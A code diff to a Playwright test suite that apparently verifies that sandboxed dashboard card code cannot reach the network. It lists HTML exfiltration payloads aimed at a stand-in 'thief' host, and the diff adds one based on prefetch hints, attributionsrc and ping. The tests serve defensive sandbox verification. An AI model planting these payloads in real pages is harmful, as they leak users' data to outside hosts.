@@ -283,6 +283,9 @@ const attacks = (thief: string): Record<string, string> => ({
   links: `<link rel="stylesheet" href="${thief}/style"><link rel="preconnect" href="${thief}">`,
   frames: `<iframe src="${thief}/frame"></iframe>
     <iframe srcdoc="<img src='${thief}/inside'><script>fetch('${thief}/deep')</script>"></iframe>`,
+  hints: `<meta http-equiv="x-dns-prefetch-control" content="on"><img attributionsrc="${thief}/source">
+    <script type="speculationrules">{"prefetch":[{"urls":["${thief}/rules"],"eagerness":"immediate"}]}</script>
+    <a id="a" href="#here" ping="${thief}/ping" attributionsrc="${thief}/click">x</a><script>a.click()</script>`,
   leaves: `<script>location.href = '${thief}/location'</script>`,
   refreshes: `<meta http-equiv="refresh" content="0;url=${thief}/refresh">`,
   posts: `<form id="f" action="${thief}/form"><input name="a" value="1"></form><script>f.submit()</script>`,
@@ -355,7 +358,8 @@ test('the code of a card reaches nothing but its own data', async ({ page, baseU
     for (const address of [`/dashboards/${board}`, `/p/${link}`, `${shop}/shop`]) {
       await page.goto(address);
       const whole = address.endsWith('/shop') ? page.frameLocator('mad-dash iframe') : page;
-      const inside = (title: string) => whole.frameLocator(`iframe[title="${title}"]`);
+      const inside = (title: string) =>
+        whole.frameLocator(`iframe[title="${title}"]`).frameLocator('iframe');
       const good = whole.locator('iframe[title="good"]');
       await good.scrollIntoViewIfNeeded({ timeout: 20_000 });
       expect(await good.getAttribute('sandbox')).toBe('allow-scripts');
@@ -419,7 +423,7 @@ test('the code of a card cannot make a frame that reaches the network', async ({
       document.body.append(frame);
       await new Promise((done) => frame.addEventListener('load', done, { once: true }));
       const state = { rows: [], columns: [], theme: 'light', language: 'en', colors: {} };
-      frame.contentWindow!.postMessage({ code: written, state }, '*', [port2]);
+      frame.contentWindow!.postMessage({ code: written, state, theme: 'light' }, '*', [port2]);
       await new Promise((done) => setTimeout(done, 700));
       frame.remove();
       return JSON.stringify(said);
